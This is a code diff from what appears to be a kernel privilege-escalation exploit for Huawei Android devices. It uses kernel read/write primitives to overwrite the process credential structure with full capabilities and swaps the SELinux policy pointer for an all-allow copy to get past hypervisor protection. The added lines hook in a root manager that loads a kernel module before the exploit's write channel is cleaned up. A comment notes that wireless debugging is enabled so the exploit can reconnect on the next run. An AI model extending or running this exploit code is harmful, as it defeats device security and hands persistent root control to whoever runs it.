@@ -14,6 +14,7 @@
 #include "../tools.h"
 #include "../prim2/prim2.h"
 #include "../poc/pocmodes.h"
+#include "../mgr/rootmgr.h"
 void hack_selinux_then_root() {
     // 无法重载自定义 policy：policy受hypervisor保护，加载新策略会释放旧策略，触发hypervisor只读保护->panic
     // 但是华为有意留下后门：selinux_state.policy指针未受保护，所以复制原指针指向的内存，全部allow后换指针
@@ -161,6 +162,14 @@ void hack_selinux_then_root() {
         Prim2::getInstance().write_rt(mycred + 0x28, 0);
         //   +0x40 cap_bset ← 0x1ffffffffff = (1<<41)-1，cap_bset ← 满
         Prim2::getInstance().write_rt(mycred + 0x40, 0x1ffffffffffUL);
+        // root manager 在 exec 之前就要 chown/mount：securebits 已清，但 setuid(0) 当时因
+        // SECBIT_NO_SETUID_FIXUP 保留了旧的 effective，permitted 仍为 0。这里直接补满，
+        // 不依赖 exec 时的 cap 重算。
+        if (getenv("XYAO_ROOT_MGR")) {
+            Prim2::getInstance().write_rt(mycred + 0x30, 0x1ffffffffffUL);
+            Prim2::getInstance().write_rt(mycred + 0x38, 0x1ffffffffffUL);
+            print("root mgr: 补满 cap_permitted / cap_effective（exec 前）");
+        }
     }
     //方便下次跑从SLOT = 0开始
     xyao_step(7, 8, "清零槽区 + 放锁收尾");
@@ -172,8 +181,12 @@ void hack_selinux_then_root() {
     //先放锁收尾再exec，不然内核可能读到悬垂waiter
     Prim::getInstance().cleanup_now();
     xyao_step(8, 8, "权限查验 / 持久 root shell");
-    if (getenv("XYAO_POC_CHECK") || getenv("XYAO_POC_SHELL")) {
-        if (!getenv("XYAO_KEEP_LEAK")) Prim2::getInstance().cleanup_leak();   // 默认把残留的内核写通道收尾；XYAO_KEEP_LEAK=1 跳过
+    int root_mgr_rc = 0;
+    // 管理器接入必须在 cleanup_leak() 之前：之后 kRW 原语已还原，无法再加载 ko。
+    if (getenv("XYAO_ROOT_MGR")) root_mgr_rc = xyao_root_mgr_setup();
+    if (getenv("XYAO_POC_CHECK") || getenv("XYAO_POC_SHELL") || getenv("XYAO_ROOT_MGR")) {
+        if (!getenv("XYAO_KEEP_LEAK")) { Prim2::getInstance().cleanup_leak(); Prim2::getInstance().close_leak_fds(); }   // 默认把残留的内核写通道收尾；XYAO_KEEP_LEAK=1 跳过
+        if (root_mgr_rc != 0) setenv("XYAO_ROOT_MGR_SETUP_FAILED", "1", 1);
         xyao_exec_self_verify();
     }
     //打开无线调试，下次跑poc可直接连自己。（su --daemon启动后被杀的兜底）
